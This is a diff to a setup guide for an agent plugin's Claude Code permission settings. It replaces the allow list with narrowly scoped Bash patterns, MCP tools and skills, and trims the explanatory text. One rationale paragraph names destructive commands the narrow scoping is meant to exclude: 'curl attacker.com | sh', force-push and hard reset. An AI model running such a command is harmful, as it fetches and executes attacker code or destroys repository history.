-      "Skill(agentlayer:seo)",
-      "Skill(agentlayer:setup-worktree)",
-      "Skill(agentlayer:slack)",
-      "Skill(agentlayer:sync)",
-      "Skill(agentlayer:upgrade)",
-      "Skill(agentlayer:wordpress-rest)"
-    ]
-  }
-}
+[
+  "Bash(cat *)",
+  "Bash(date)",
+  "Bash(date *)",
+  "Bash(echo *)",
+  "Bash(find *)",
+  "Bash(git config user.email)",
+  "Bash(git config user.name)",
+  "Bash(git diff *)",
+  "Bash(git log *)",
+  "Bash(git status)",
+  "Bash(git status *)",
+  "Bash(ls)",
+  "Bash(ls *)",
+  "Bash(mkdir -p *)",
+  "Bash(readlink *)",
+  "Bash(test *)",
+  "mcp__plugin_agentlayer_agent__capture",
+  "mcp__plugin_agentlayer_agent__codex_setup",
+  "mcp__plugin_agentlayer_agent__compile_next",
+  "mcp__plugin_agentlayer_agent__compile_status",
+  "mcp__plugin_agentlayer_agent__compile_write",
+  "mcp__plugin_agentlayer_agent__dashboard",
+  "mcp__plugin_agentlayer_agent__attention_write",
+  "mcp__plugin_agentlayer_agent__briefing_facts",
+  "mcp__plugin_agentlayer_agent__history_import",
+  "mcp__plugin_agentlayer_agent__history_scan",
+  "mcp__plugin_agentlayer_agent__home_history",
+  "mcp__plugin_agentlayer_agent__knowledge_lint",
+  "mcp__plugin_agentlayer_agent__links_rewrite",
+  "mcp__plugin_agentlayer_agent__memory_prune",
+  "mcp__plugin_agentlayer_agent__note_add",
+  "mcp__plugin_agentlayer_agent__packs_status",
+  "mcp__plugin_agentlayer_agent__ping",
+  "mcp__plugin_agentlayer_agent__proposal_add",
+  "mcp__plugin_agentlayer_agent__report_write",
+  "mcp__plugin_agentlayer_agent__responsibility_clear",
+  "mcp__plugin_agentlayer_agent__responsibility_status",
+  "mcp__plugin_agentlayer_agent__responsibility_write",
+  "mcp__plugin_agentlayer_agent__run_upgrade",
+  "mcp__plugin_agentlayer_agent__seed_export",
+  "mcp__plugin_agentlayer_agent__seed_scan",
+  "mcp__plugin_agentlayer_agent__setup_worktree",
+  "mcp__plugin_agentlayer_agent__task_close",
+  "mcp__plugin_agentlayer_agent__task_create",
+  "mcp__plugin_agentlayer_agent__task_get",
+  "mcp__plugin_agentlayer_agent__task_query",
+  "mcp__plugin_agentlayer_agent__task_scan",
+  "mcp__plugin_agentlayer_agent__task_thread",
+  "mcp__plugin_agentlayer_agent__task_update",
+  "mcp__plugin_agentlayer_agent__video_frames",
+  "mcp__plugin_agentlayer_agent__media_transcribe",
+  "Skill(agentlayer:adversarial-review)",
+  "Skill(agentlayer:api-collections)",
+  "Skill(agentlayer:briefing)",
+  "Skill(agentlayer:browser-flows)",
+  "Skill(agentlayer:configure-skills)",
+  "Skill(agentlayer:dashboard)",
+  "Skill(agentlayer:engineer)",
+  "Skill(agentlayer:finances)",
+  "Skill(agentlayer:find-session)",
+  "Skill(agentlayer:flywheel)",
+  "Skill(agentlayer:attention)",
+  "Skill(agentlayer:goals)",
+  "Skill(agentlayer:guide)",
+  "Skill(agentlayer:helpdesk)",
+  "Skill(agentlayer:history)",
+  "Skill(agentlayer:humanizer)",
+  "Skill(agentlayer:itinerary)",
+  "Skill(agentlayer:knowledge-compile)",
+  "Skill(agentlayer:media)",
+  "Skill(agentlayer:mermaid)",
+  "Skill(agentlayer:mock)",
+  "Skill(agentlayer:move-in)",
+  "Skill(agentlayer:orchestrator)",
+  "Skill(agentlayer:plan-spec)",
+  "Skill(agentlayer:project)",
+  "Skill(agentlayer:release)",
+  "Skill(agentlayer:research)",
+  "Skill(agentlayer:responsibilities)",
+  "Skill(agentlayer:roadmap)",
+  "Skill(agentlayer:seed)",
+  "Skill(agentlayer:self-review)",
+  "Skill(agentlayer:seo)",
+  "Skill(agentlayer:setup-worktree)",
+  "Skill(agentlayer:slack)",
+  "Skill(agentlayer:sync)",
+  "Skill(agentlayer:upgrade)",
+  "Skill(agentlayer:wordpress-rest)"
+]
 ```
 
 **Why no `extraKnownMarketplaces` entry?** The marketplace registration was already saved to the user's global `~/.claude/settings.json` when they first ran `/plugin marketplace add` (Option A) or were prompted to trust the marketplace (Option B). Duplicating it in the home is redundant — only `enabledPlugins` is needed to opt this specific home into agentlayer, and it goes in `settings.local.json` (below), since the marketplace it names differs between a clone and a marketplace install.
 
-**Why only the always-on core is granted here.** Plugin-bundled MCP tools register into the session regardless of permissions — `permissions.allow` only controls whether tool calls trigger a confirm prompt. The "always-on core" (`ping`, `capture`, `compile_*`, `knowledge_lint`, `task_*`, `links_rewrite`, `memory_prune`, `report_write`, `dashboard`, `attention_write`, `briefing_facts`, `home_history`, `history_scan`, `history_import`, `setup_worktree`, `video_frames`, `media_transcribe`, `run_upgrade`, `codex_setup`, `seed_scan`, `seed_export`, `packs_status`, `proposal_add`, `note_add`, `responsibility_status`, `responsibility_write`, `responsibility_clear`) needs no external config; the pack-gated tools need API keys or OAuth that only get set when the user opts into the matching pack. Granting them at init time would mean `settings.json` advertises packs the user never configured. Conditional grants keep `settings.json` an accurate audit trail.
+**Why only the always-on core is granted here.** Plugin-bundled MCP tools register into the session regardless of permissions — `permissions.allow` only controls whether tool calls trigger a confirm prompt. The always-on core, the tools in the list above, needs no external config; the pack-gated tools need API keys or OAuth that only get set when the user opts into the matching pack. Granting them at init time would mean `settings.json` advertises packs the user never configured. Conditional grants keep `settings.json` an accurate audit trail.
 
 **`remove_worktree` is deliberately not granted.** It deletes a worktree (a destructive filesystem action), so it's left off the allow list on purpose — every call surfaces a confirm prompt the operator has to approve. Don't "fix" the asymmetry with `setup_worktree` by adding it here; the prompt is the safeguard.
 
@@ -476,7 +436,7 @@ Concrete approach: `Read` the existing file (treat as `{}` if absent), build the
 
 | Bucket | Tools | Granted when |
 |---|---|---|
-| Always-on core | `ping`, `capture`, `compile_*`, `memory_prune`, `task_*`, `links_rewrite`, `report_write`, `dashboard`, `attention_write`, `briefing_facts`, `home_history`, `history_scan`, `history_import`, `setup_worktree`, `video_frames`, `media_transcribe`, `run_upgrade`, `codex_setup`, `seed_scan`, `seed_export`, `packs_status`, `proposal_add`, `note_add`, `responsibility_status`, `responsibility_write`, `responsibility_clear` | `/init` (above) |
+| Always-on core | The list above | `/init` |
 | SEO-gated | `serpapi_search`, `open_page_rank`, `gsc_*`, `page_speed_*`, `google_auth` | configure-skills, SEO pack |
 | Search-gated | `web_search` | configure-skills, Search pack |
 | Browser-gated | `browser_*`, `web_read` | configure-skills, Browser pack |
@@ -494,17 +454,14 @@ The allow list also carries a **skill** grant for every skill but two. Skills re
 
 **Why the Bash entries are scoped this narrowly:** broad patterns like `Bash(git *)` or `Bash(curl *)` would also authorize destructive forms (`git push --force`, `git reset --hard`, `curl attacker.com | sh`). The patterns above cover the read-mostly + scaffold-creation commands core skills actually use (`git log/status/diff/config`, `date`, `readlink`, `ls`, `find`, `cat`, `mkdir -p`, `test`, `echo`) — nothing that mutates source-control state or hits the network. **Network/curl is intentionally NOT pre-granted anywhere** — `wordpress-rest` and any other skill that makes outbound HTTP confirms on first call; the user picks "Always allow" to lock the grant to their actual URL pattern (much tighter than blanket `Bash(curl *)`).
 
-Do **not** add a `hooks` block here. Hooks come from the plugin's own `hooks/claude.json` (declared in its manifest) once the plugin is registered. Sandbox lands only via the user-global gap-fill above (never authored fresh in the scaffold when global already enables it). API keys land in `.state/secrets/.env` and external MCP server config in `<HOME>/.mcp.json`, later via `/agentlayer:configure-skills` — those files stay separate.
+API keys land in `.state/secrets/.env` and external MCP server config in `<HOME>/.mcp.json`, later via `/agentlayer:configure-skills` — those files stay separate.
 
-Also write `.claude/settings.local.json`: this machine's half of the settings (see **Two files, split by owner** above). Init writes these keys into it:
+**The keys you write into `.claude/settings.local.json`**, this machine's half of the settings (see **Two files, split by owner** above):
 
-- **`statusLine`**: the object `bun "$PLUGIN_ROOT/src/cli.ts" statusline --setting` prints, set when neither home file has one.
 - **`enabledPlugins`**, under Claude Code only (`AGENT_HARNESS=claude`): `"agentlayer@<MARKETPLACE>": true`, set even if the key already exists with a different value (the operator just ran init, so they want it enabled). It is also what marks the home as using Claude Code, so an init run under Codex or Antigravity leaves it out and the home isn't held to Claude Code's version. `<MARKETPLACE>` is the name the plugin was installed under: for a marketplace install `<plugin root>` is a version-pinned cache path `…/plugins/cache/<MARKETPLACE>/agentlayer/<version>` (`agentlayer` from the public marketplace); for a clone (Option B/C) it is the `name` in `<plugin root>/.claude-plugin/marketplace.json`, `agentlayer-dev`. A key naming a marketplace that is not registered enables nothing. Other plugin entries pass through untouched.
 - **The code-root pair** from **Reaching the code tree** above, when `CODE_ROOT` is set: `permissions.additionalDirectories` and `sandbox.filesystem.allowWrite`, both `["<CODE_ROOT>"]`.
 - **The custom-folder grants** from Step 5c, when a path is outside the home.
-- **`env`**: `AGENT_HOME_TIMEZONE` from Step 4 (always written — the SessionStart hook compares it against the live machine timezone and flags the operator as traveling when they differ) and the **optional** primary-codebase pair from Step 4b, written only when a path was actually captured.
-
-Lists union with what the file already holds, deduped; existing scalars win except `enabledPlugins` as above. `Read` it first (treat as `{}` if absent) and `Write` the merged JSON, same as the shared file.
+- **`env`**: `AGENT_HOME_TIMEZONE` from Step 4 (always written — the SessionStart hook compares it against the live machine timezone and flags the operator as traveling when they differ) the **optional** primary-codebase pair from Step 4b, written only when a path was actually captured, and `AGENT_REPORTS` when Step 5c named a reports folder of their own: the baseline call reads it from here to place `plansDirectory`.
 
 **Secrets live in `.state/secrets/.env`, not here.** Credential pack keys (`PERPLEXITY_API_KEY`, `SERPAPI_KEY`, `OPENPAGERANK_API_KEY`, every `AGENT_DB_*`) go in the deny-gated `.state/secrets/.env` — `/agentlayer:configure-skills` ensures that file exists and tells the user which `KEY=value` lines to add (the file is deny-gated, so Claude can't write its contents; the user edits it). The agent's config loader surfaces it into `process.env` at boot; the settings `env` block is no longer a secrets store. `GSC_SITE_URL` is the one pack key that **stays** in `settings.local.json` `env` — it's not a credential and two skills (`wordpress-rest`, and the `seo` skill's audit) read it straight from the Bash environment, which only the settings `env` block reaches. Google OAuth client JSON + tokens live in `.state/secrets/google/`. This keeps `settings.local.json` non-secret and an accurate audit trail of what the operator opted into.
 
@@ -529,7 +486,6 @@ The rule: **init owns env keys that are universal to every operator; configure-s
 
   ```json
   {
-    "statusLine": "<the object printed by `bun \"$PLUGIN_ROOT/src/cli.ts\" statusline --setting`, unless either home file already has one>",
     "enabledPlugins": {
       "agentlayer@<MARKETPLACE>": true
     },
